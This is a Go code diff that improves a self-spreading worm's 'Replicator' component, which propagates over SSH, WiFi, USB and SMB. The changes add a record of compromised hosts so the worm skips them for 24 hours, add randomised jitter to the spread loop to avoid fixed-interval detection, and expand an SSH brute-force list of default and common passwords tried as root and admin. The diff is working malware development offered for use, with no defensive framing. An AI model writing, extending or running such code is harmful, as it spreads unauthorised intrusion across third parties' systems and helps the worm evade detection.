@@ -22,6 +22,7 @@ type Replicator struct {
 	done     chan struct{}
 	scanner  ScannerTargetProvider
 	exploits []string
+	seen     map[string]time.Time
 }
 
 type SpreadResult struct {
@@ -39,6 +40,7 @@ func New() *Replicator {
 	return &Replicator{
 		results: make(chan SpreadResult, 256),
 		done:    make(chan struct{}),
+		seen:    make(map[string]time.Time),
 	}
 }
 
@@ -87,6 +89,24 @@ func (r *Replicator) Stop() {
 	close(r.done)
 }
 
+// markSeen records a host as already compromised so we don't re-attack it.
+func (r *Replicator) markSeen(host string) {
+	r.mu.Lock()
+	r.seen[host] = time.Now()
+	r.mu.Unlock()
+}
+
+// isSeen returns true if the host was compromised in the last 24 hours.
+func (r *Replicator) isSeen(host string) bool {
+	r.mu.Lock()
+	t, ok := r.seen[host]
+	r.mu.Unlock()
+	if !ok {
+		return false
+	}
+	return time.Since(t) < 24*time.Hour
+}
+
 func (r *Replicator) spreadLoop() {
 	for {
 		select {
@@ -100,7 +120,10 @@ func (r *Replicator) spreadLoop() {
 		r.tryWiFiSpread()
 		r.tryUSBSpread()
 		r.tryLateralSMB()
-		time.Sleep(60 * time.Second)
+		// Jitter: 30s to 90s instead of fixed 60s
+		base := int64(60 * time.Second)
+		jitter := time.Duration(rand.Int63n(base))
+		time.Sleep(time.Duration(base/2) + jitter)
 	}
 }
 
@@ -115,6 +138,9 @@ func (r *Replicator) trySSHSpread() bool {
 	spread := false
 
 	for _, host := range hosts {
+		if r.isSeen(host) {
+			continue
+		}
 		for _, key := range keys {
 			select {
 			case <-r.done:
@@ -122,6 +148,7 @@ func (r *Replicator) trySSHSpread() bool {
 			default:
 			}
 			if r.trySSHKey(host, key) {
+				r.markSeen(host)
 				spread = true
 				break
 			}
@@ -132,14 +159,26 @@ func (r *Replicator) trySSHSpread() bool {
 		"root", "admin", "password", "123456", "12345678",
 		"qwerty", "letmein", "welcome", "passw0rd", "vagrant",
 		"ubuntu", "debian", "centos", "raspberry", "pi", "toor",
+		"changeme", "default", "master", "test", "guest",
+		"oracle", "mysql", "postgres", "redis", "mongo",
+		"server", "linux", "support", "1234", "12345",
+		"123456789", "1q2w3e4r", "P@ssw0rd", "abc123", "password1",
+		"iloveyou", "monkey", "dragon", "shadow", "sunshine",
+		"trustno1", "football", "baseball", "batman", "access",
+		"hello", "charlie", "donald", "!@#$%^&*", "administrator",
 	}
 	for _, host := range hosts {
+		if r.isSeen(host) {
+			continue
+		}
 		for _, pass := range passwords {
 			if r.trySSHPass(host, "root", pass) {
+				r.markSeen(host)
 				spread = true
 				break
 			}
 			if r.trySSHPass(host, "admin", pass) {
+				r.markSeen(host)
 				spread = true
 				break
 			}
